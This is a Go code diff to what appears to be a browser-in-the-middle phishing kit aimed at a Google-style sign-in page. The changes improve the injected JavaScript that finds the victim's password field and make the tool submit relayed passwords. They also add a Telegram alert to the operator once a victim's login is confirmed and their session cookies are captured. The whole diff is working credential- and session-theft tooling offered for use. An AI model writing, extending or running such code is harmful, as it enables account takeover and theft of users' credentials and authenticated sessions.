@@ -656,6 +656,7 @@ type bitmMsg struct {
 	Text   string  `json:"text"`
 	User   string  `json:"user"`
 	Pass   string  `json:"pass"`
+	Kind   string  `json:"kind"`
 	ID     string  `json:"i"`
 	Js     string  `json:"j"`
 	Tx     string  `json:"tx"`
@@ -784,7 +785,8 @@ const bitmPassFieldJS = `(function(){
 	for(var i=0;i<l.length;i++){var e=l[i],b=e.getBoundingClientRect();
 		if(!b.width||!b.height)continue;
 		if(e.id==="identifierId"||e.type==="email"||e.type==="hidden")continue;
-		if(e.type==="password"||e.type==="text")return e}
+		if(e.type==="hidden"||e.type==="checkbox"||e.type==="radio"||e.type==="submit"||e.type==="button")continue;
+		return e}
 	return null})()`
 
 func (b *BitmSession) hasPass() bool {
@@ -802,8 +804,9 @@ func (b *BitmSession) setPassword(val string) bool {
 	return raw == "1"
 }
 
-func (b *BitmSession) submit(user, pass string) {
-	usePass := pass != "" && b.hasPass()
+func (b *BitmSession) submit(m *bitmMsg) {
+	user, pass := m.User, m.Pass
+	usePass := m.Kind == "pass" && m.Pass != ""
 	sel, val := "#identifierId, input[type=email]", user
 	if usePass {
 		sel, val = "", pass
@@ -1091,7 +1094,7 @@ func (b *BitmSession) handleMsg(m *bitmMsg) {
 			"type": "mouseWheel", "x": m.X, "y": m.Y, "deltaX": 0, "deltaY": m.D,
 		})
 	case "submit":
-		b.submit(m.User, m.Pass)
+		b.submit(m)
 	case "k":
 		base := map[string]any{
 			"key":                   m.K,
@@ -1819,6 +1822,10 @@ func (b *BitmSession) pollCookies() {
 			b.mgr.p.promoteStage(b.sid, database.StageAuthenticated)
 			sid := b.mgr.p.sids[b.sid]
 			log.Success("[%d] [%s] bitm login confirmed, session cookies captured", sid, b.pl.Name)
+			// the telegram notifier is only wired to the proxy path; a bitm
+			// login has to raise it itself (it includes the 2s settle and the
+			// per-session dedup)
+			go b.mgr.p.sendTelegramNotificationForSession(b.sid)
 		})
 	}
 }
